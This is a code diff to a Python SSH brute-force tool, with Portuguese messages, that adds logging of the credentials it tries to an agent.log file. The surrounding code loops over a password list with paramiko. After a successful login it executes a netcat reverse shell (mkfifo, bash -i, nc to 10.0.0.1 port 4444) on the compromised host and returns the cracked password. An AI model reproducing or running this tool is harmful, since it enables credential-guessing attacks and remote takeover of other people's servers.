@@ -12,11 +12,12 @@ def ssh_brute_force(host, username, passwordList):
             client.connect(host, username=username, password=password)
             
             horario = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+            mensagem = f"Autenticação SSH bem-sucedida! Usuário: {username}, Senha: {password} às {horario}"
 
             with open("agent.log", "a", encoding="utf-8") as arquivo:
-                arquivo.write(f"[{horario}] {mensagem}\n")
+                arquivo.write(f"{mensagem}\n")
             
-            print(f"Autenticação SSH bem-sucedida! Usuário: {username}, Senha: {password} às {horario}")
+            print(mensagem)
 
             comandoReverse = "mkfifo /tmp/f; cat /tmp/f | bash -i 2>&1 | nc 10.0.0.1 4444 > /tmp/f"
             stdin, stdout, stderr = client.exec_command(comandoReverse)
@@ -24,7 +25,10 @@ def ssh_brute_force(host, username, passwordList):
             client.close()
             return host, password
         except paramiko.AuthenticationException:
-            print(f"Falha na autenticação SSH. Usuário: {username}, Senha: {password}")
+            mensagem = f"Falha na autenticação SSH. Usuário: {username}, Senha: {password}"
+            with open("agent.log", "a", encoding="utf-8") as arquivo:
+                arquivo.write(f"{mensagem}\n")
+            print(mensagem)
             continue
     return None, None
 
